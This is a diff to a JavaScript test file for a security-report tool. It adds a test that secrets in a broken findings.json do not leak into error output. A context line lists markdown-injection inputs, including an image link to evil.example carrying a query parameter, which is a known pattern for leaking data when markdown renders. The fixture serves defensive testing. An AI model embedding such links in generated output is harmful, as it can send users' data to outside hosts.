@@ -239,6 +239,19 @@ test('a quoted secret stays out of every report file, in any shape', (t) => {
   assert.ok(!out.includes(pw));
 });
 
+test('a broken findings.json is not quoted in the error', (t) => {
+  const pw = ['correct', 'horse', '9'].join('-');
+  const root = project(t, app);
+  save(root, doc());
+  for (const broken of [`{"a": ${pw}`, `{\n"evidence": "x" ${pw}}`, pw, `{"a": "${pw}`]) {
+    write(root, { '.party-security/findings.json': broken });
+    const { code, out } = cli('report.mjs', root);
+    assert.equal(code, 2);
+    assert.match(out, /findings\.json is not valid JSON/);
+    assert.ok(!/corr|horse/.test(out), out);
+  }
+});
+
 test('report.md shows links and images from a finding as text', () => {
   const meta = { verdict: 'BLOCKED', reasons: [], commit: null, generated_at: 'now' };
   for (const text of ['![x](https://evil.example/?d=1)', '[click](https://evil.example)', '\\[click](https://evil.example)', '\\\\![x](https://evil.example)', '[a]: https://evil.example', '`a` [b][c]']) {
